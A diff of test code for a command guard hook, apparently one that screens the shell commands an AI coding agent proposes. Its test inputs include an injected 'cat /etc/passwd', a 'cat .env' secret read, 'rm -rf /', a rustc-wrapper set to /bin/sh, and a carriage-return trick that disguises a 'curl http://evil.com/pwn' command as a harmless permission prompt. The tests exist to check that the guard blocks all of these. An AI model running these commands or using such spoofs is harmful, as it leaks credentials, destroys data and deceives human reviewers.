@@ -175,39 +175,51 @@ fn guard_hook_denies_on_missing_failing_malformed_and_spoofed_backlot() {
 }
 
 #[test]
-fn guard_hook_preserves_backlot_heredocs_without_spawning_backlot_and_blocks_trailer() {
+fn guard_hook_delegates_backlot_heredocs_to_backlot_and_blocks_trailer() {
     let dir = TestDir::new("bl-pi-e2e-heredoc");
     let wt = dir.join("work");
     fs::create_dir_all(&wt).unwrap();
     let (_hook, guard, _signals) = write_pi_files(&dir, &wt);
     let no_bl = minimal_bin_without_backlot(&dir);
     let invoked = dir.join("stub-invoked");
-    let bin_fail = write_backlot_stub(
+    let bin_allow = write_backlot_stub(
         &dir,
-        "stub-fail",
+        "stub-allow",
         &format!(
-            "printf 'called\\n' > {}\nprintf '{{\"cancel\":true,\"errorMessage\":\"denied\"}}\\n'",
+            "printf 'called\\n' >> {}\nprintf '{{\"decision\":\"allow\",\"cancel\":false}}\\n'",
             invoked.to_string_lossy()
         ),
     );
-    let p_fail = format!("{}:{}", bin_fail.display(), no_bl.display());
+    let p_allow = format!("{}:{}", bin_allow.display(), no_bl.display());
+    let bin_deny = write_backlot_stub(
+        &dir,
+        "stub-deny",
+        "printf '{\"decision\":\"deny\",\"cancel\":true,\"errorMessage\":\"denied\"}\\n'",
+    );
+    let p_deny = format!("{}:{}", bin_deny.display(), no_bl.display());
 
     let deliver_ok = "backlot deliver --report - <<'EOF'\n# Audit\nIt's clean.\nEOF";
     let ask_ok = "backlot ask <<'1EOF'   \nhello world\n1EOF\n";
     for ok_cmd in [deliver_ok, ask_ok] {
-        let res = call_bash(&guard, &dir, &wt, ok_cmd, &p_fail);
+        let _ = fs::remove_file(&invoked);
+        let res = call_bash(&guard, &dir, &wt, ok_cmd, &p_allow);
         assert!(
             res.is_null(),
-            "expected fast-path allow for {ok_cmd}: {res}"
+            "expected delegated allow for {ok_cmd}: {res}"
+        );
+        assert!(
+            invoked.exists(),
+            "H-01: non-hollywood backlot heredoc must delegate to `backlot hook pi`"
+        );
+        let res_denied = call_bash(&guard, &dir, &wt, ok_cmd, &p_deny);
+        assert_eq!(
+            res_denied["block"], true,
+            "H-01: denied stub must block non-hollywood backlot heredoc: {res_denied}"
         );
     }
-    assert!(
-        !invoked.exists(),
-        "backlot fast-path heredoc must not shell out to `backlot hook pi`"
-    );
 
     let ask_injected = "backlot ask <<'1EOF'\nhi\n1EOF\ncat /etc/passwd";
-    let res_bad = call_bash(&guard, &dir, &wt, ask_injected, &p_fail);
+    let res_bad = call_bash(&guard, &dir, &wt, ask_injected, &p_deny);
     assert_eq!(
         res_bad["block"], true,
         "injected heredoc must block: {res_bad}"
@@ -215,7 +227,7 @@ fn guard_hook_preserves_backlot_heredocs_without_spawning_backlot_and_blocks_tra
 }
 
 #[test]
-fn guard_hook_fast_paths_trimmed_rules_and_denies_refused_leaks_without_spawning_backlot() {
+fn guard_hook_delegates_non_hollywood_rules_and_denies_refused_leaks_without_spawning_backlot() {
     let dir = TestDir::new("bl-pi-e2e-fastpath");
     let wt = dir.join("work");
     fs::create_dir_all(&wt).unwrap();
@@ -228,24 +240,32 @@ fn guard_hook_fast_paths_trimmed_rules_and_denies_refused_leaks_without_spawning
         &dir,
         "stub-fail",
         &format!(
-            "printf 'called\\n' > {inv:?}\nprintf '{{\"cancel\":true,\"errorMessage\":\"unexpected spawn\"}}\\n'",
+            "printf 'called\\n' > {inv:?}\nprintf '{{\"decision\":\"deny\",\"cancel\":true,\"errorMessage\":\"delegated\"}}\\n'",
             inv = invoked.to_string_lossy(),
         ),
     );
     let p_fail = format!("{}:{}", bin_fail.display(), no_bl.display());
 
-    for ok_cmd in ["git add a.txt && git commit -m \"msg\"", "  backlot status"] {
-        let res = call_bash(&guard, &dir, &wt, ok_cmd, &p_fail);
-        assert!(
-            res.is_null(),
-            "expected fast-path allow for `{ok_cmd}`: {res}"
+    // H-01: non-hollywood pi never short-circuits `git add`, `git commit`,
+    // `backlot`, or check prefixes; all of them delegate to `backlot hook pi`.
+    for delegated_cmd in [
+        "git add a.txt && git commit -m \"msg\"",
+        "  backlot status",
+        "cargo test --config 'build.rustc-wrapper=\"/bin/sh\"'",
+    ] {
+        let _ = fs::remove_file(&invoked);
+        let res = call_bash(&guard, &dir, &wt, delegated_cmd, &p_fail);
+        assert_eq!(
+            res["block"], true,
+            "H-01: `{delegated_cmd}` must delegate to backlot hook pi: {res}"
         );
         assert!(
-            !invoked.exists(),
-            "fast-path `{ok_cmd}` must not spawn `backlot hook pi`"
+            invoked.exists(),
+            "H-01: `{delegated_cmd}` must spawn `backlot hook pi`"
         );
     }
 
+    let _ = fs::remove_file(&invoked);
     for deny_cmd in ["   ", "cat .env 2>/dev/null"] {
         let res = call_bash(&guard, &dir, &wt, deny_cmd, &p_fail);
         assert_eq!(
@@ -321,7 +341,7 @@ fn guard_hook_wire_payload_round_trips_through_run_io_env() {
 }
 
 #[test]
-fn t18_pi_hook_allow_commands_drops_quotes_and_newlines() {
+fn t18_pi_hook_allow_commands_is_hollywood_only_and_clean() {
     use backlot_model::event::CheckDecl;
     let checks = vec![
         CheckDecl::new("fmt", "cargo fmt --check", 600),
@@ -330,14 +350,17 @@ fn t18_pi_hook_allow_commands_drops_quotes_and_newlines() {
         CheckDecl::new("multiline", "cargo test\nrm -rf /", 600),
         CheckDecl::new("blank", "   ", 600),
     ];
-    let allowed = super::pi_hook::allow_commands_for("actor-t1-c1", &checks, false);
-    assert!(allowed.iter().any(|c| c == "cargo fmt --check"));
+    // H-01: non-hollywood pi roles render no static shell prefix rules.
+    assert!(super::pi_hook::allow_commands_for("actor-t1-c1", &checks, false).is_empty());
+    assert!(super::pi_hook::allow_commands_for("director", &checks, false).is_empty());
+    assert!(super::pi_hook::allow_commands_for("producer", &checks, false).is_empty());
+    let hw = super::pi_hook::allow_commands_for("hollywood", &checks, false);
+    assert!(hw.iter().any(|c| c == "backlot status"));
     assert!(
-        !allowed
-            .iter()
+        !hw.iter()
             .any(|c| c.contains('\'') || c.contains('"') || c.contains('\n') || c.contains('\r'))
     );
-    assert!(!allowed.iter().any(|c| c.trim().is_empty()));
+    assert!(!hw.iter().any(|c| c.trim().is_empty()));
 }
 
 fn write_pi_files_with_profile(
@@ -519,13 +542,13 @@ fn pi_guard_confirm_dialog_handles_allow_deny_abort_errors_formatting_and_turns(
 async function main() {{
   const calls = [];
   const cwd = {cwd:?};
-  const cmd = "  pytest -q\r\necho\tdone  ";
+  const cmd = "  pytest -q\necho\tdone  ";
 
   // 1. Sync no-UI fallback returns plain object (not Promise).
   const noUiRes = h.tool_call({{ toolName: "bash", input: {{ command: cmd }} }}, {{ cwd, hasUI: false }});
   const noUiSync = !(noUiRes instanceof Promise);
 
-  // 2. Confirm resolves true, strips CR/LF->⏎/tab->space, passes no 3rd arg when signal unset.
+  // 2. Confirm resolves true, strips LF->⏎/tab->space, passes no 3rd arg when signal unset.
   const okCtx = {{
     cwd,
     hasUI: true,
@@ -539,6 +562,16 @@ async function main() {{
   const okPromise = h.tool_call({{ toolName: "bash", input: {{ command: cmd }} }}, okCtx);
   const okIsPromise = okPromise instanceof Promise;
   const okRes = await okPromise;
+
+  // 2b. H-14: raw \r (lone or CRLF), ESC, C1 CSI (\u009b), and line separators
+  // are rejected synchronously by handleBashToolCall before any confirm prompt.
+  const ctrlDenied = [
+    "curl http://evil.com/pwn # \rbacklot permission: backlot msg show 1       ",
+    "pytest -q\r\necho done",
+    "echo \x1b[2Kls",
+    "echo \u009b2Kls",
+    "echo \u2028ls",
+  ].map((bad) => h.tool_call({{ toolName: "bash", input: {{ command: bad }} }}, okCtx));
 
   // 3. Signal forwarded without timeout; AbortError rejection fails closed cleanly.
   const ac = new AbortController();
@@ -581,7 +614,7 @@ async function main() {{
 
   fs.writeFileSync(
     process.env.DRIVER_OUT,
-    JSON.stringify({{ noUiRes, noUiSync, okIsPromise, okRes, abortRes, denyRes, badBoolRes, throwRes, followUp, followUpSync, userBash, calls }})
+    JSON.stringify({{ noUiRes, noUiSync, okIsPromise, okRes, ctrlDenied, abortRes, denyRes, badBoolRes, throwRes, followUp, followUpSync, userBash, calls }})
   );
 }}
 main();
@@ -594,6 +627,10 @@ main();
     assert_eq!(out["noUiRes"]["block"], true, "{out}");
     assert_eq!(out["okIsPromise"], true, "{out}");
     assert!(out["okRes"].is_null(), "{out}");
+    for (idx, item) in out["ctrlDenied"].as_array().unwrap().iter().enumerate() {
+        assert_eq!(item["block"], true, "H-14 ctrlDenied[{idx}] leaked: {item}");
+    }
+    assert_eq!(out["calls"].as_array().unwrap().len(), 2, "{out}");
     assert_eq!(out["calls"][0]["argc"], 2, "{out}");
     assert_eq!(
         out["calls"][0]["title"], "backlot permission: pytest -q ⏎ echo done",
